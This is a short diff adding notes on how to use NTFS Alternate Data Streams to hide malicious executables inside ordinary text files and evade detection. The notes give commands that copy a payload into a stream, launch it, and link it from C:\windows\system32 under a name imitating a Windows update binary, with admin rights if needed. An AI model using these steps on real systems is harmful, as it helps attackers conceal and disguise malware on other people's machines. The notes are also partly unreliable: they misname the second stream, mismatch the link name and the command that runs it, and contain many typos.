@@ -1,0 +1,24 @@
+We have 2 strams for any file created 
+1) Data Stream:- Default stream that contains the data of the file
+2) Resource Stream :- Conatins metadata of the file. 
+
+
+We can use ADS to hide maliciou excetables in legitimate files. This will also evade detection. 
+
+
+
+================================
+
+
+Step 1) Create new test file in TEMP and hide the exe in the file 
+        notepad logs.txt:<EXE file name>
+                      or
+        type payload.exe > test.txt:payload.exe
+
+Step 2) We can start the payload. If this doesn't work, we can create a link to start the program
+        start test.txt:payload.exe
+
+Step 3) Move to "C:\windows\system32". If this doens't allow to create, then run as cmd as admin
+        mklink wupdat.exe <Full path test.txt:payload.exe>
+
+Step 4) just run "wupdate" to start the program. 
